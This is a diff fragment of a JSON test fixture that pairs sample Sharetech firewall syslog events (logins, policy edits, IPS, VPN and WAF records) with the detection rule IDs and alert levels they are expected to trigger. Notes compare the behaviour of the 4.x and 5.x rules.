+  "event": "Oct  8 15:33:57 fw1 syslog_sys[26298]: CEF:0|Sharetech|NU-8700C|9.0.3|1402|SYSTEM_EVENT_POLICY|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893975000 suser=fwadmin src=198.51.100.60 SharetechManagementIP=10.0.0.1 act=Edit cs1Label=Path cs1=Policy > Incoming cs2Label=Function cs2=Incoming cs3Label=Name cs3=Any",
+  "location": "192.0.2.1",
+  "rules": [
+   "100567"
+  ],
+  "from4x": "100567 L10",
+  "note": "policy changed from a public address",
+  "fields": {
+   "tags": "sharetech.public-source"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[26298]: CEF:0|Sharetech|NU-8700C|9.0.3|1499|SYSTEM_EVENT_ROUTE|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893975000 suser=fwadmin src=10.0.0.51 SharetechManagementIP=10.0.0.1 act=Edit cs1Label=Path cs1=Network > Routing cs2Label=Function cs2=Static Route cs3Label=Name cs3=r1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100566"
+  ],
+  "from4x": "100566 L5",
+  "note": "a system event type without its own rule still reports, with its name"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 sandstorm: CEF:0|Sharetech|NU-8700C|9.0.3|130|SANDSTORM_RESULT|10|deviceExternalId=P00000001 dvchost=NU-8700C src=10.0.0.70 cs1Label=File cs1=a.exe",
+  "location": "192.0.2.1",
+  "rules": [
+   "100506"
+  ],
+  "from4x": "100506 L3",
+  "note": "an event type not seen yet (unknown program name too): reported at level 3 with its name",
+  "fields": {
+   "event.dataset": "sharetech.other",
+   "event.provider": "SANDSTORM_RESULT",
+   "event.code": "130"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=127.0.0.1 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none",
+  "note": "5.x near miss: a successful login from 127/8 is neither internal (100571) nor public (100580), as in 4.x"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=2001:db8::20 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [
+   "100580"
+  ],
+  "from4x": "100580 L8",
+  "note": "5.x: an IPv6 source is outside the RFC 1918 ranges, so public (4.x negate srcip)"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=WEB_SERVER cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=GPL_WEB_SERVER_403_Forbidden act=Log act=Drop proto=TCP src=203.0.113.166 dst=10.0.4.177 spt=80 dpt=53936 cat=2101201",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "5.x: an error-response signature stays excluded even with a duplicate key (4.x tried 100526 at level 0 first)"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=trojan cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_TROJAN_Test_Beacon act=Log act=Drop proto=TCP src=10.0.3.41 dst=203.0.113.200 spt=50123 dpt=443 cat=2027082",
+  "location": "192.0.2.1",
+  "rules": [
+   "100528"
+  ],
+  "from4x": "100528 L12",
+  "note": "5.x: a compromise signature set (lower case: 4.x compared case-insensitively) wins over a duplicate key, as 4.x tried 100528 (L12) before 100505"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=SCAN cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3=CVE-2021-44228 msg=ET_EXPLOIT_Test act=Log proto=TCP src=10.0.0.66 dst=10.0.0.9 spt=51515 dpt=80 cat=2009358",
+  "location": "192.0.2.1",
+  "rules": [
+   "100527"
+  ],
+  "from4x": "100527 L10",
+  "note": "5.x: an internal source of an intrusion set wins over the CVE rule (4.x 100527 L10 before 100524 L8)"
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=bob src=198.51.100.31 cs2Label=Event cs2=reject",
+  "location": "192.0.2.1",
+  "rules": [
+   "100577"
+  ],
+  "from4x": "100577 L5",
+  "note": "5.x: VPN event compared case-insensitively, as in 4.x"
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=bob src=198.51.100.31 cs2Label=Event cs2=LOGIN",
+  "location": "192.0.2.1",
+  "rules": [
+   "100576"
+  ],
+  "from4x": "100576 L3",
+  "note": "5.x: VPN login in capitals"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.230 cs4Label=DstServer cs4=10.0.0.4:443 cs5Label=Url cs5=https://198.51.100.11%2Fx cs6Label=Event cs6=[920350] Host header is missing SharetechAction=Log cat=Protocol Violation cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100530"
+  ],
+  "from4x": "100530 L6",
+  "note": "5.x: a WAF category without a rule of its own stays on 100530"
+ }
+]
